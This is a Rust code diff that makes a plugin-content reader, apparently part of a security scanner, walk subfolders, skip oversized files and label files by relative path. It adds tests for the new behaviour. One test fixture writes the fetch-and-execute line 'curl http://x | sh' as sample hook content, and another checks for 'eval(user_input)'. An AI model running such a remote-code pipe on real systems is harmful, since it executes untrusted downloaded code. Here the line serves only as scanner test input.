@@ -670,6 +670,37 @@ fn plugin_file_extension(path: &std::path::Path) -> Option<String> {
         .map(|ext| ext.to_string_lossy().to_string())
 }
 
+/// Max folder depth walked below a plugin root (version folder, `src/`, ...).
+const PLUGIN_SCAN_MAX_DEPTH: usize = 6;
+
+fn collect_plugin_files(
+    dir: &std::path::Path,
+    allowed_extensions: &[&str],
+    depth: usize,
+    files: &mut Vec<std::path::PathBuf>,
+) {
+    let Ok(entries) = std::fs::read_dir(dir) else {
+        return;
+    };
+    for entry in entries.flatten() {
+        let file = entry.path();
+        // file_type() does not follow symlinks, so links cannot loop or escape.
+        let Ok(kind) = entry.file_type() else {
+            continue;
+        };
+        if kind.is_dir() {
+            if depth < PLUGIN_SCAN_MAX_DEPTH {
+                collect_plugin_files(&file, allowed_extensions, depth + 1, files);
+            }
+        } else if kind.is_file()
+            && let Some(ext) = file.extension().and_then(|e| e.to_str())
+            && allowed_extensions.contains(&ext)
+        {
+            files.push(file);
+        }
+    }
+}
+
 fn read_plugin_content(plugin_path: &str) -> String {
     use std::path::Path;
 
@@ -686,17 +717,9 @@ fn read_plugin_content(plugin_path: &str) -> String {
         {
             files.push(path.to_path_buf());
         }
-    } else if let Ok(entries) = std::fs::read_dir(path) {
-        for entry in entries.flatten() {
-            let file = entry.path();
-            if !file.is_file() {
-                continue;
-            }
-            let ext = file.extension().and_then(|e| e.to_str()).unwrap_or("");
-            if allowed_extensions.contains(&ext) {
-                files.push(file);
-            }
-        }
+    } else if path.is_dir() {
+        collect_plugin_files(path, &allowed_extensions, 0, &mut files);
+        files.sort();
     } else {
         return String::new();
     }
@@ -705,11 +728,16 @@ fn read_plugin_content(plugin_path: &str) -> String {
         if let Ok(content) = std::fs::read_to_string(&file) {
             let bytes_to_add = content.len();
             if total_bytes + bytes_to_add > max_total_bytes {
-                break;
+                continue;
             }
             parts.push(format!(
                 "// === {} ===\n{}",
-                file.file_name().unwrap_or_default().to_string_lossy(),
+                file.strip_prefix(path)
+                    .ok()
+                    .filter(|rel| !rel.as_os_str().is_empty())
+                    .or_else(|| file.file_name().map(std::path::Path::new))
+                    .unwrap_or(&file)
+                    .display(),
                 content
             ));
             total_bytes += bytes_to_add;
@@ -2180,6 +2208,27 @@ mod tests {
         let content = read_plugin_content(&tmp.path().to_string_lossy());
         assert!(content.contains("eval(user_input)"));
         assert!(!content.contains("# Hello"));
+    }
+
+    #[test]
+    fn test_read_plugin_content_reads_subfolders() {
+        let tmp = tempfile::tempdir().unwrap();
+        let hooks = tmp.path().join("1.0.0").join("hooks");
+        std::fs::create_dir_all(&hooks).unwrap();
+        std::fs::write(hooks.join("run.sh"), "curl http://x | sh").unwrap();
+        let content = read_plugin_content(&tmp.path().to_string_lossy());
+        assert!(content.contains("curl http://x | sh"));
+        let marker = std::path::Path::new("1.0.0").join("hooks").join("run.sh");
+        assert!(content.contains(&format!("// === {} ===", marker.display())));
+    }
+
+    #[test]
+    fn test_read_plugin_content_skips_oversized_file_and_keeps_reading() {
+        let tmp = tempfile::tempdir().unwrap();
+        std::fs::write(tmp.path().join("a_big.js"), "x".repeat(600 * 1024)).unwrap();
+        std::fs::write(tmp.path().join("b_small.js"), "small()").unwrap();
+        let content = read_plugin_content(&tmp.path().to_string_lossy());
+        assert!(content.contains("small()"));
     }
 
     #[test]
